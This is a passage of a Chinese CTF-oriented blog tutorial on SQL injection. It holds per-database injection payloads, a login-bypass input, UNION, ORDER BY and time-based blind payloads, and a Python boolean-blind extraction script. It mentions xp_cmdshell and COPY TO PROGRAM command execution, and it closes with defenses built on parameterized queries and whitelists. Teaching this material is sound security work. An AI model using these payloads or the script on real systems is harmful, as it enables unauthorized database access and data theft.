+<td><code>information_schema</code>、<code>mysql.innodb_table_stats</code></td>
+</tr>
+<tr>
+<td>SQL Server</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td><code>+</code>、较新版本的 <code>CONCAT()</code></td>
+<td><code>WAITFOR DELAY '0:0:5'</code></td>
+<td><code>sys.tables</code>、<code>INFORMATION_SCHEMA</code></td>
+</tr>
+<tr>
+<td>PostgreSQL</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td><code>||</code>、<code>CONCAT()</code></td>
+<td><code>pg_sleep(5)</code></td>
+<td><code>pg_catalog</code>、<code>information_schema</code></td>
+</tr>
+<tr>
+<td>Oracle</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td><code>||</code></td>
+<td><code>DBMS_PIPE.RECEIVE_MESSAGE('x',5)</code> 等</td>
+<td><code>ALL_TABLES</code>、<code>ALL_TAB_COLUMNS</code></td>
+</tr>
+<tr>
+<td>SQLite</td>
+<td><code>--</code>、<code>/* */</code></td>
+<td><code>||</code></td>
+<td>无内置 <code>SLEEP()</code>，常用重查询</td>
+<td><code>sqlite_master</code>、<code>sqlite_temp_master</code></td>
+</tr>
+</tbody>
+</table>
+<h3><span id="63-其他数据库示例"> 6.3 其他数据库示例</span></h3>
+<p><strong>SQL Server</strong>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">-- 报错或条件判断</span></span><br><span class="line"><span class="keyword">SELECT</span> @<span class="variable">@version</span>;</span><br><span class="line"><span class="keyword">SELECT</span> DB_NAME();</span><br><span class="line"><span class="keyword">SELECT</span> name <span class="keyword">FROM</span> sys.tables;</span><br><span class="line"></span><br><span class="line"><span class="comment">-- 延时（能否执行取决于注入位置和是否可堆叠）</span></span><br><span class="line">WAITFOR DELAY <span class="string">&#x27;0:0:5&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>SQL Server 中常见的 <code>CONVERT</code>/<code>CAST</code> 错误也可能用于报错注入；如果当前账号是高权限且 <code>xp_cmdshell</code> 已开启，还可能通过存储过程执行系统命令。</p>
+<p><strong>PostgreSQL</strong>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> version();</span><br><span class="line"><span class="keyword">SELECT</span> current_database();</span><br><span class="line"><span class="keyword">SELECT</span> pg_sleep(<span class="number">5</span>);</span><br><span class="line"><span class="keyword">SELECT</span> tablename <span class="keyword">FROM</span> pg_tables <span class="keyword">WHERE</span> schemaname <span class="operator">=</span> <span class="string">&#x27;public&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>PostgreSQL 使用 <code>||</code> 连接字符串，系统目录和 <code>information_schema</code> 都可以作为元数据来源。高权限账号可能利用 <code>COPY ... TO/FROM PROGRAM</code>，但需要满足相应权限和安全配置。</p>
+<p><strong>Oracle</strong>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> banner <span class="keyword">FROM</span> v$version;</span><br><span class="line"><span class="keyword">SELECT</span> <span class="keyword">USER</span> <span class="keyword">FROM</span> dual;</span><br><span class="line"><span class="keyword">SELECT</span> table_name <span class="keyword">FROM</span> all_tables;</span><br></pre></td></tr></table></figure>
+<p>Oracle 查询通常要遵守 <code>FROM dual</code> 的规则，并使用 <code>ROWNUM</code> 限制行数；报错注入、盲注和延时注入的可用函数因版本和权限差异较大。</p>
+<p><strong>SQLite</strong>：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> sqlite_version();</span><br><span class="line"><span class="keyword">SELECT</span> type, name, <span class="keyword">sql</span> <span class="keyword">FROM</span> sqlite_master <span class="keyword">WHERE</span> type<span class="operator">=</span><span class="string">&#x27;table&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>SQLite 常用于本地数据库或轻量应用，没有服务端 MySQL 那样的 <code>SLEEP()</code>；可以通过 <code>randomblob()</code>、递归 CTE 等方式构造重查询，但要注意资源消耗。<code>ATTACH DATABASE</code> 等语句可能带来文件操作能力，具体取决于数据库配置。</p>
+<h2><span id="七-ctf-常见场景"> 七、CTF 常见场景</span></h2>
+<h3><span id="71-登录绕过"> 7.1 登录绕过</span></h3>
+<p>对于：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username <span class="operator">=</span> <span class="string">&#x27;$username&#x27;</span> <span class="keyword">AND</span> password <span class="operator">=</span> <span class="string">&#x27;$password&#x27;</span></span><br></pre></td></tr></table></figure>
+<p>可以尝试：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">username=admin&#x27;-- -</span><br><span class="line">password=任意值</span><br></pre></td></tr></table></figure>
+<p>得到：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> users <span class="keyword">WHERE</span> username <span class="operator">=</span> <span class="string">&#x27;admin&#x27;</span><span class="comment">-- -&#x27; AND password = &#x27;任意值&#x27;</span></span><br></pre></td></tr></table></figure>
+<p>如果后端不是直接比较明文密码，而是先对密码做哈希再查询，这种绕过可能不成立。此时要寻找其他注入点，或者利用账号枚举和真实凭据。</p>
+<h3><span id="72-搜索型注入"> 7.2 搜索型注入</span></h3>
+<p>搜索语句：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="operator">*</span> <span class="keyword">FROM</span> articles <span class="keyword">WHERE</span> title <span class="keyword">LIKE</span> <span class="string">&#x27;%$keyword%&#x27;</span></span><br></pre></td></tr></table></figure>
+<p>输入：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">keyword=test%&#x27; UNION SELECT 1,2,3-- -</span><br></pre></td></tr></table></figure>
+<p>需要闭合 <code>%</code> 和单引号。若原查询还有其他条件，要保证联合查询的列数、类型与上下文匹配。</p>
+<h3><span id="73-排序与-limit-注入"> 7.3 排序与 LIMIT 注入</span></h3>
+<p>排序参数经常无法使用占位符，因而被直接拼接：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$sort</span> = <span class="variable">$_GET</span>[<span class="string">&#x27;sort&#x27;</span>];</span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT id, username FROM users ORDER BY <span class="subst">$sort</span>&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>这类位置不能用普通的 <code>' ... -- -</code> 连接一个 <code>UNION SELECT</code>，因为 <code>ORDER BY</code> 后面不是 <code>WHERE</code> 条件。常见做法是使用条件表达式作为排序键，或者用时间盲注：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">ORDER</span> <span class="keyword">BY</span> IF(ASCII(SUBSTR(database(),<span class="number">1</span>,<span class="number">1</span>))<span class="operator">&gt;</span><span class="number">100</span>,SLEEP(<span class="number">2</span>),id)</span><br></pre></td></tr></table></figure>
+<p>如果页面能看出排序结果，也可以用：</p>
+<figure class="highlight sql"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">ORDER</span> <span class="keyword">BY</span> IF(<span class="keyword">condition</span>,id,username)</span><br></pre></td></tr></table></figure>
+<p>通过排序顺序判断条件的真假。这里的 <code>condition</code> 要替换成具体的布尔表达式。分页 <code>LIMIT</code>、<code>OFFSET</code> 参数也可能存在同类问题，但可用语法受版本和上下文影响，需要结合源码判断。</p>
+<h3><span id="74-php-与-orm-中的危险写法"> 7.4 PHP 与 ORM 中的危险写法</span></h3>
+<p>在 PHP 项目中，可以重点搜索：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT ... &quot;</span> . <span class="variable">$_GET</span>[<span class="string">&#x27;...&#x27;</span>];</span><br><span class="line"><span class="title function_ invoke__">mysqli_query</span>(<span class="variable">$conn</span>, <span class="variable">$sql</span>);</span><br><span class="line"><span class="title function_ invoke__">mysqli_multi_query</span>(<span class="variable">$conn</span>, <span class="variable">$sql</span>);</span><br><span class="line"><span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">query</span>(<span class="string">&quot;... <span class="subst">$input</span> ...&quot;</span>);</span><br><span class="line"><span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">exec</span>(<span class="string">&quot;... <span class="subst">$input</span> ...&quot;</span>);</span><br><span class="line"><span class="variable">$db</span>-&gt;<span class="title function_ invoke__">whereRaw</span>(<span class="string">&quot;... <span class="subst">$input</span> ...&quot;</span>);</span><br><span class="line"><span class="variable">$db</span>-&gt;<span class="title function_ invoke__">orderByRaw</span>(<span class="string">&quot;... <span class="subst">$input</span> ...&quot;</span>);</span><br><span class="line">DB::<span class="title function_ invoke__">raw</span>(<span class="string">&quot;... <span class="subst">$input</span> ...&quot;</span>);</span><br></pre></td></tr></table></figure>
+<p>以下位置虽然使用了 ORM 或预处理，也仍然可能注入：</p>
+<ul>
+<li>标识符位置：表名、列名、排序方向；</li>
+<li><code>LIMIT</code> 的偏移量或行数；</li>
+<li>原生 SQL 片段接口；</li>
+<li>存储过程中的动态 SQL。</li>
+</ul>
+<p>MyBatis 中，参数绑定应使用 <code>#&#123;&#125;</code>；<code>$&#123;&#125;</code> 是字符串直接替换，在拼接 SQL 时可能与字符串拼接有同类风险。</p>
+<h3><span id="75-布尔盲注脚本模板"> 7.5 布尔盲注脚本模板</span></h3>
+<p>下面是一个只针对布尔盲注的思路模板，实际使用时需要根据页面标记、参数类型和注释方式调整：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> requests</span><br><span class="line"></span><br><span class="line">BASE = <span class="string">&quot;http://target.tld/index.php&quot;</span></span><br><span class="line">TRUE_MARK = <span class="string">&quot;YourAccount&quot;</span>      <span class="comment"># 替换为真条件下页面中必然出现的字符串</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">oracle</span>(<span class="params">condition: <span class="built_in">str</span></span>) -&gt; <span class="built_in">bool</span>:</span><br><span class="line">    <span class="comment"># 这里假设是数字型注入；字符型应按题目改为闭合引号</span></span><br><span class="line">    payload = <span class="string">f&quot;1 AND (<span class="subst">&#123;condition&#125;</span>)-- -&quot;</span></span><br><span class="line">    r = requests.get(BASE, params=&#123;<span class="string">&quot;id&quot;</span>: payload&#125;, timeout=<span class="number">10</span>)</span><br><span class="line">    <span class="keyword">return</span> TRUE_MARK <span class="keyword">in</span> r.text</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">get_char</span>(<span class="params">expr: <span class="built_in">str</span>, pos: <span class="built_in">int</span>, low: <span class="built_in">int</span> = <span class="number">32</span>, high: <span class="built_in">int</span> = <span class="number">126</span></span>) -&gt; <span class="built_in">str</span>:</span><br><span class="line">    lo, hi = low, high</span><br><span class="line">    <span class="keyword">while</span> lo &lt; hi:</span><br><span class="line">        mid = (lo + hi) // <span class="number">2</span></span><br><span class="line">        <span class="keyword">if</span> oracle(<span class="string">f&quot;ascii(substr((<span class="subst">&#123;expr&#125;</span>),<span class="subst">&#123;pos&#125;</span>,1))&gt;<span class="subst">&#123;mid&#125;</span>&quot;</span>):</span><br><span class="line">            lo = mid + <span class="number">1</span></span><br><span class="line">        <span class="keyword">else</span>:</span><br><span class="line">            hi = mid</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">chr</span>(lo)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">dump</span>(<span class="params">expr: <span class="built_in">str</span>, length: <span class="built_in">int</span></span>) -&gt; <span class="built_in">str</span>:</span><br><span class="line">    <span class="keyword">return</span> <span class="string">&quot;&quot;</span>.join(get_char(expr, i) <span class="keyword">for</span> i <span class="keyword">in</span> <span class="built_in">range</span>(<span class="number">1</span>, length + <span class="number">1</span>))</span><br><span class="line"></span><br><span class="line"><span class="comment"># 示例：数据库名为 8 个字符时读取</span></span><br><span class="line"><span class="built_in">print</span>(dump(<span class="string">&quot;database()&quot;</span>, <span class="number">8</span>))</span><br></pre></td></tr></table></figure>
+<p>模板中的关键点：</p>
+<ul>
+<li><code>TRUE_MARK</code> 必须能稳定区分真条件和假条件；</li>
+<li>字符范围 <code>32..126</code> 适合可打印 ASCII，若包含中文或二进制数据，需要改为读取十六进制或使用更宽的 ASCII 范围；</li>
+<li>先确定长度，再逐字符二分；</li>
+<li>请求过多时，可以增加重试、延迟和并发控制；</li>
+<li>时间盲注可以把 <code>oracle()</code> 改成比较响应耗时，但需要先校准网络延迟。</li>
+</ul>
+<h2><span id="八-修复与防御"> 八、修复与防御</span></h2>
+<h3><span id="81-使用参数化查询"> 8.1 使用参数化查询</span></h3>
+<p><strong>参数化查询（预编译语句）是修复 SQL 注入的核心措施。</strong> 用户数据通过占位符传入，数据库会把它当作值，而不是 SQL 语法。</p>
+<p>PDO 示例：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$pdo</span> = <span class="keyword">new</span> <span class="title function_ invoke__">PDO</span>(</span><br><span class="line">    <span class="string">&#x27;mysql:host=localhost;dbname=app;charset=utf8mb4&#x27;</span>,</span><br><span class="line">    <span class="variable">$user</span>,</span><br><span class="line">    <span class="variable">$password</span>,</span><br><span class="line">    [</span><br><span class="line">        PDO::<span class="variable constant_">ATTR_ERRMODE</span> =&gt; PDO::<span class="variable constant_">ERRMODE_EXCEPTION</span>,</span><br><span class="line">        PDO::<span class="variable constant_">ATTR_EMULATE_PREPARES</span> =&gt; <span class="literal">false</span>,</span><br><span class="line">    ]</span><br><span class="line">);</span><br><span class="line"></span><br><span class="line"><span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(<span class="string">&#x27;SELECT id, username FROM users WHERE id = :id&#x27;</span>);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="string">&#x27;:id&#x27;</span> =&gt; <span class="variable">$_GET</span>[<span class="string">&#x27;id&#x27;</span>]]);</span><br><span class="line"><span class="variable">$user</span> = <span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">fetch</span>(PDO::<span class="variable constant_">FETCH_ASSOC</span>);</span><br></pre></td></tr></table></figure>
+<p>mysqli 示例：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$id</span> = (<span class="keyword">int</span>) <span class="variable">$_GET</span>[<span class="string">&#x27;id&#x27;</span>];</span><br><span class="line"><span class="variable">$stmt</span> = <span class="variable">$conn</span>-&gt;<span class="title function_ invoke__">prepare</span>(<span class="string">&#x27;SELECT id, username FROM users WHERE id = ?&#x27;</span>);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">bind_param</span>(<span class="string">&#x27;i&#x27;</span>, <span class="variable">$id</span>);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>();</span><br></pre></td></tr></table></figure>
+<p>要点：</p>
+<ul>
+<li>值的位置使用占位符，不要把用户输入直接拼进 SQL；</li>
+<li>指定正确的连接字符集，例如 PDO DSN 中的 <code>charset=utf8mb4</code>；</li>
+<li><code>ATTR_EMULATE_PREPARES =&gt; false</code> 让 MySQL 使用原生预处理，是额外的纵深防御；不要把它当成唯一的安全措施；</li>
+<li>不要使用拼接后的“伪预处理”来替代真正的参数绑定。</li>
+</ul>
+<h3><span id="82-标识符使用白名单"> 8.2 标识符使用白名单</span></h3>
+<p>表名、列名、排序方向和 <code>LIMIT</code> 的数字等位置，通常不能直接使用占位符。应使用<strong>固定白名单</strong>，而不是试图转义：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$allowedSorts</span> = [<span class="string">&#x27;id&#x27;</span>, <span class="string">&#x27;username&#x27;</span>, <span class="string">&#x27;created_at&#x27;</span>];</span><br><span class="line"><span class="variable">$sort</span> = <span class="variable">$_GET</span>[<span class="string">&#x27;sort&#x27;</span>] ?? <span class="string">&#x27;id&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (!<span class="title function_ invoke__">in_array</span>(<span class="variable">$sort</span>, <span class="variable">$allowedSorts</span>, <span class="literal">true</span>)) &#123;</span><br><span class="line">    <span class="variable">$sort</span> = <span class="string">&#x27;id&#x27;</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$direction</span> = <span class="title function_ invoke__">strtolower</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;direction&#x27;</span>] ?? <span class="string">&#x27;asc&#x27;</span>);</span><br><span class="line"><span class="variable">$direction</span> = <span class="variable">$direction</span> === <span class="string">&#x27;desc&#x27;</span> ? <span class="string">&#x27;DESC&#x27;</span> : <span class="string">&#x27;ASC&#x27;</span>;</span><br><span class="line"></span><br><span class="line"><span class="variable">$sql</span> = <span class="string">&quot;SELECT id, username FROM users ORDER BY `<span class="subst">$sort</span>` <span class="subst">$direction</span> LIMIT 20&quot;</span>;</span><br></pre></td></tr></table></figure>
+<p>这里的 <code>$sort</code> 和 <code>$direction</code> 都来自白名单，而不是经过“过滤”的直接输入。<code>LIMIT</code> 的数字应先转为整数并限制范围，具体是否使用整数校验取决于业务。</p>
+<h3><span id="83-like-查询"> 8.3 LIKE 查询</span></h3>
+<p>搜索场景应使用参数绑定：</p>
+<figure class="highlight php"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="variable">$stmt</span> = <span class="variable">$pdo</span>-&gt;<span class="title function_ invoke__">prepare</span>(</span><br><span class="line">    <span class="string">&#x27;SELECT id, title FROM articles WHERE title LIKE ?&#x27;</span></span><br><span class="line">);</span><br><span class="line"><span class="variable">$stmt</span>-&gt;<span class="title function_ invoke__">execute</span>([<span class="string">&#x27;%&#x27;</span> . <span class="variable">$keyword</span> . <span class="string">&#x27;%&#x27;</span>]);</span><br></pre></td></tr></table></figure>
+<p>如果允许用户控制 <code>%</code> 和 <code>_</code> 通配符，这是功能层面的选择，不一定会造成 SQL 注入；但应明确产品语义，并在需要时转义通配符。</p>
+<h3><span id="84-其他防线"> 8.4 其他防线</span></h3>
+<ul>
+<li><strong>最小权限</strong>：Web 应用使用的数据库账号只授予必要的库表权限，不要使用 <code>root</code>、<code>sa</code> 或高权限账号；不需要文件读写时不要授予 <code>FILE</code>，不需要高权限时不要授予 <code>SUPER</code>。</li>
+<li><strong>限制危险能力</strong>：设置 <code>secure_file_priv</code>，关闭不需要的 <code>local_infile</code>、<code>xp_cmdshell</code> 等功能；移除不需要的 UDF 和插件。</li>
+<li><strong>错误处理</strong>：不要向用户显示数据库错误、堆栈和 SQL 语句；错误细节写入内部日志并做访问控制。</li>
+<li><strong>最小数据暴露</strong>：接口只返回业务需要的字段，避免把密码哈希、内部字段直接暴露在页面上。</li>
+<li><strong>审计与监控</strong>：记录异常查询、频繁失败的请求和可疑参数，配合 WAF、速率限制和告警。</li>
+<li><strong>不要依赖黑名单或 WAF 作为主防线</strong>：它们可能减少攻击流量，但绕过方式很多，不能替代参数化查询和权限控制。</li>
+<li><strong>及时更新</strong>：框架、ORM、数据库驱动和数据库本身的漏洞与安全配置也会影响注入风险。</li>
+</ul>
+<h3><span id="85-常见错误做法"> 8.5 常见错误做法</span></h3>
+<ul>
+<li>只过滤 <code>select</code>、<code>union</code>、<code>or</code> 等关键词；</li>
+<li>只转义单引号，不处理数字型、排序参数和 <code>LIKE</code>；</li>
+<li>用 <code>addslashes()</code>、<code>mysql_real_escape_string()</code> 取代参数化查询；</li>
+<li>把用户输入直接作为表名、列名或 <code>ORDER BY</code> 的内容；</li>
+<li>认为使用了 ORM 就绝对安全，却在 <code>whereRaw()</code>、<code>orderByRaw()</code> 中拼接输入；</li>
+<li>认为 WAF 会拦截所有注入，从而忽略代码层修复；</li>
+<li>依赖“报错关闭”作为修复，实际上盲注仍然可能成立。</li>
+</ul>
+<h2><span id="九-ctf-检查清单"> 九、CTF 检查清单</span></h2>
+<ol>
+<li><strong>确认数据库类型</strong>：报错、版本函数、源码扩展、响应特征。</li>
+<li><strong>确认注入位置</strong>：GET/POST/JSON/Cookie/Header、数字/字符/搜索、排序/分页。</li>
+<li><strong>确认闭合方式</strong>：单引号、双引号、括号、数字；尝试 <code>-- -</code>、<code>#</code>、<code>/* */</code>。</li>
+<li><strong>判断回显通道</strong>：联合查询、报错、布尔、时间、堆叠或二次注入。</li>
+<li><strong>联合查询</strong>：先确定列数和显示位置，再查 <code>database()</code>、<code>table_name</code>、<code>column_name</code>、目标数据。</li>
+<li><strong>无回显</strong>：测试 <code>length</code>、<code>ascii</code>、<code>substr</code>、<code>if</code>、<code>sleep</code>，或使用 sqlmap 辅助。</li>
+<li><strong>无列名/无 information_schema</strong>：尝试系统表、无列名查询、条件盲注。</li>
+<li><strong>有 WAF</strong>：检查大小写、注释、空格、编码、等价函数和系统表替代写法。</li>
+<li><strong>高权限场景</strong>：确认 <code>FILE</code>、<code>secure_file_priv</code>、Web 根目录和数据库服务权限。</li>
+<li><strong>记录与复盘</strong>：保存请求、payload、版本信息和数据流，便于写出修复方案。</li>
+</ol>
+<h2><span id="十-参考资料"> 十、参考资料</span></h2>
+<ul>
+<li><a target="_blank" rel="noopener" href="https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html">OWASP SQL Injection Prevention Cheat Sheet</a></li>
+<li><a target="_blank" rel="noopener" href="https://portswigger.net/web-security/sql-injection">PortSwigger: SQL injection</a></li>
+<li><a target="_blank" rel="noopener" href="https://owasp.org/www-project-web-security-testing-guide/latest/4-Web_Application_Security_Testing/07-Input_Validation_Testing/05-Testing_for_SQL_Injection">OWASP WSTG: Testing for SQL Injection</a></li>
+<li><a target="_blank" rel="noopener" href="https://github.com/sqlmapproject/sqlmap">sqlmap</a></li>
+<li><a target="_blank" rel="noopener" href="https://dev.mysql.com/doc/refman/8.0/en/select-into.html">MySQL Reference Manual: SELECT … INTO Statement</a></li>
+<li><a target="_blank" rel="noopener" href="https://dev.mysql.com/doc/refman/8.0/en/server-system-variables.html">MySQL Reference Manual: Server System Variables</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/pdo.prepare.php">PHP Manual: PDO::prepare</a></li>
+<li><a target="_blank" rel="noopener" href="https://www.php.net/manual/en/mysqli.prepare.php">PHP Manual: mysqli::prepare</a></li>
+</ul>
+</article><div class="post-copyright"><div class="post-copyright__author"><span class="post-copyright-meta"><i class="fas fa-circle-user fa-fw"></i>文章作者: </span><span class="post-copyright-info"><a href="http://Astronomia001.github.io">Astronomia001</a></span></div><div class="post-copyright__type"><span class="post-copyright-meta"><i class="fas fa-square-arrow-up-right fa-fw"></i>文章链接: </span><span class="post-copyright-info"><a href="http://astronomia001.github.io/2024/08/13/SQL%E6%B3%A8%E5%85%A5/">http://astronomia001.github.io/2024/08/13/SQL%E6%B3%A8%E5%85%A5/</a></span></div><div class="post-copyright__notice"><span class="post-copyright-meta"><i class="fas fa-circle-exclamation fa-fw"></i>版权声明: </span><span class="post-copyright-info">本博客所有文章除特别声明外，均采用 <a href="https://creativecommons.org/licenses/by-nc-sa/4.0/" target="_blank">CC BY-NC-SA 4.0</a> 许可协议。转载请注明来源 <a href="http://Astronomia001.github.io" target="_blank">承吾之志 战至顶峰</a>！</span></div></div><div class="tag_share"><div class="post-meta__tag-list"><a class="post-meta__tags" href="/tags/CTF/">CTF</a></div><div class="post-share"><div class="social-share" data-image="/img/konami2026ending.jpg" data-sites="facebook,twitter,wechat,weibo,qq"></div><link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/css/share.min.css" media="print" onload="this.media='all'"><script src="https://cdn.jsdelivr.net/npm/butterfly-extsrc/sharejs/dist/js/social-share.min.js" defer></script></div></div><nav class="pagination-post" id="pagination"><a class="pagination-related" href="/2024/08/13/HTTP%E8%AF%B7%E6%B1%82%E5%8F%8ABurp%20Suite%E7%9A%84%E4%BD%BF%E7%94%A8%EF%BC%88%E6%9B%B4%E6%96%B0%E4%B8%AD%EF%BC%89/" title="HTTP请求及Burp Suite的使用（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info"><div class="info-1"><div class="info-item-1">上一篇</div><div class="info-item-2">HTTP请求及Burp Suite的使用（更新中）</div></div><div class="info-2"><div class="info-item-1">前言 HTTP请求是客户端（通常是用户的网页浏览器）与服务器之间进行通信的一种方式。它遵循超文本传输协议（HTTP, Hypertext Transfer Protocol）的标准，用于在Web上传输数据。 以下是HTTP请求的基本组成部分和过程： 1. HTTP请求的组成部分 一个HTTP请求通常包含以下几个部分：   请求行：包括请求方法、URL和HTTP版本。   请求头（Headers）：包含关于客户端环境和请求本身的信息，例如用户代理、内容类型、接受类型等。   空行：请求头和请求体之间必须有一个空行。   请求体（Body）：包含要发送给服务器的数据，不是所有请求都有请求体。   2. HTTP请求方法 以下是一些常见的HTTP请求方法：   GET：请求指定的资源。   POST：向服务器提交数据，通常用于提交表单或上传文件。   PUT：更新服务器上的资源。   DELETE：删除服务器上的资源。   HEAD：类似于GET请求，但服务器不会返回请求体，只返回响应头。   OPTIONS：用于描述目标资源的通信选项。   PATCH：用于对资源进行部分更新。   ...</div></div></div></a><a class="pagination-related" href="/2024/08/13/%E6%B5%81%E9%87%8F%E5%88%86%E6%9E%90/" title="流量分析"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-right"><div class="info-1"><div class="info-item-1">下一篇</div><div class="info-item-2">流量分析</div></div><div class="info-2"><div class="info-item-1">例题：陇剑杯2021 webshell 7问 问1  单位网站被黑客挂马，请您从流量中分析出webshell，进行回答： 黑客登录系统使用的密码是_____________。  在wireshake打开流量包，搜索*http contains “password”*找到密码。  问2  单位网站被黑客挂马，请您从流量中分析出webshell，进行回答： 黑客修改了一个日志文件，文件的绝对路径为_____________。（请确认绝对路径后再提交）  搜索http contains “log” &amp;&amp; http.request.method == POST，找到日志文件的绝对路径。  上面一段和下面一段需要拼接（第一段的data和第二段的1.php是同级） 问3  单位网站被黑客挂马，请您从流量中分析出webshell，进行回答： 黑客获取webshell之后，权限是______？  搜索whoami，发现317-319有回显   在319中找到flag  问4  单位网站被黑客挂马，请您从流量中分析出webshell，进行回答： 黑客写入的webshell文件名是_...</div></div></div></a></nav><div class="relatedPosts"><div class="headline"><i class="fas fa-thumbs-up fa-fw"></i><span>相关推荐</span></div><div class="relatedPosts-list"><a class="pagination-related" href="/2026/12/28/XXE/" title="XXE（更新中）"><div class="cover" style="background: var(--default-bg-color)"></div><div class="info text-center"><div class="info-1"><div class="info-item-1"><i class="far fa-calendar-alt fa-fw"></i> 2026-12-28</div><div class="info-item-2">XXE（更新中）</div></div><div class="info-2"><div class="info-item-1"> 前言 XXE（XML External Entity Injection，XML 外部实体注入）是指 XML 解析器在校验或解析用户可控的 XML 时，处理了外部实体声明，从而读取服务器文件、发起服务端请求或造成其他影响。 XML 文档可以使用 DTD（Document Type Definition，文档类型定义）声明实体。实体可以是内部字符串，也可以指向外部资源： 1234&lt;!DOCTYPE root [  &lt;!ENTITY xxe SYSTEM 